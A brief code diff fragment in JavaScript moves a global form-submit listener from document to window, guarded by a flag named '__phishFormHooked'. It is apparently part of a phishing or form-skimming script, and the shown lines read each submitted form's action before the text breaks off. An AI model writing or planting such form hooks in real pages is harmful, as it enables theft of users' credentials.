@@ -24,7 +24,7 @@
   };
   if (!window.__phishFormHooked) {
     window.__phishFormHooked = true;
-    document.addEventListener('submit', function (ev) {
+    window.addEventListener('submit', function (ev) {
       var f = ev.target;
       var action = f.getAttribute('action') || location.href;
       var x;
